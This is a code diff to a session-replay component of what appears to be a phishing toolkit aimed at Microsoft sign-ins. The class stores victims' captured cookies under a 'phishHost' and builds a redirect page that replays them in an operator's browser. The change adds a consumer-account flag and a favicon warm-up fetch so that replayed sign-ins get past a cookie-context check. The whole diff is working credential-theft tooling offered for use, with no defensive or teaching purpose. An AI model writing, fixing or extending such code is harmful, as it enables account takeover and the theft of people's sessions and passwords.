@@ -202,13 +202,16 @@ class LiveSessionStore {
     return now + this.persistMs;
   }
 
-  register({ cookies, targetUrl, phishHost, ttlMs, sidName, sidDomain, sourceId }) {
+  register({ cookies, targetUrl, phishHost, ttlMs, sidName, sidDomain, sourceId, consumer }) {
     const token = crypto.randomBytes(16).toString('base64url');
     this.tokens.set(token, {
       token,
       cookies: cookies || [],
       targetUrl: targetUrl || `https://${phishHost}/`,
       phishHost: phishHost || '',
+      // Consumer (MSA) realm: the warm-up hop must not pre-fetch the authorize
+      // document (see handle()). Work replays keep the old warm-up.
+      consumer: !!consumer,
       createdAt: this.clock(),
       // Copy-then-paste needs a longer window than a click-through open; an
       // entry may override the store default.
@@ -375,12 +378,19 @@ class LiveSessionStore {
     // this origin's client storage before the app boots - without it a reused
     // operator profile reuses the previous victim's cached MSAL token.
     const resetUrl = `${origin}/.sable/reset?to=${encodeURIComponent(target)}`;
+    // Consumer (MSA) replays must NOT pre-fetch the authorize document: that GET
+    // mints the MSA sign-in context once, the navigation then renders the same
+    // page for a SECOND context, and the password POST is answered
+    // `contextID ... did not have a matching cookie`. Warm the origin/upstream
+    // with an inert same-origin subresource instead, so the authorize is fetched
+    // exactly once - like a visitor's first hit.
+    const warm = entry.consumer ? `${origin}/favicon.ico` : target;
     const html = '<!doctype html><html><head><meta charset="utf-8"><title>Opening…</title>'
       + `<link rel="preconnect" href="${origin}" crossorigin>`
       + '</head><body><script>'
-      + `var T=${JSON.stringify(target)},R=${JSON.stringify(resetUrl)},d=false;`
+      + `var W=${JSON.stringify(warm)},R=${JSON.stringify(resetUrl)},d=false;`
       + 'function go(){if(d)return;d=true;location.replace(R);}'
-      + `try{fetch(T,{mode:'no-cors',cache:'no-store'}).then(go,go);}catch(e){go();}`
+      + `try{fetch(W,{mode:'no-cors',cache:'no-store'}).then(go,go);}catch(e){go();}`
       + 'setTimeout(go,4000);'
       + '<\/script></body></html>';
     headers['content-type'] = 'text/html; charset=utf-8';
